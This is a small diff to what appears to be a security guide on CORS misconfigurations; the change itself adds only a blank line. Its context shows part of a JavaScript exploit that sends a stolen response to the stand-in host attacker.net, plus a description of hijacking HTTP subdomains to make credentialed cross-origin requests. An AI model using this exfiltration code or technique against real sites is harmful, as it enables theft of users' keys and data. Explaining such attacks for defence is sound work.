@@ -252,6 +252,7 @@ function reqListener() {
     location='//attacker.net/log?key='+this.responseText; 
 };
 ```
+
 ### Trusted Insecure Protocols
 
 If the server whitelists HTTP subdomains of its own domain, an attacker can exploit this by hijacking traffic to any HTTP subdomain via a man-in-the-middle attack. Since the subdomain uses HTTP (unencrypted), the attacker can inject malicious JavaScript that makes credentialed CORS requests to the target.
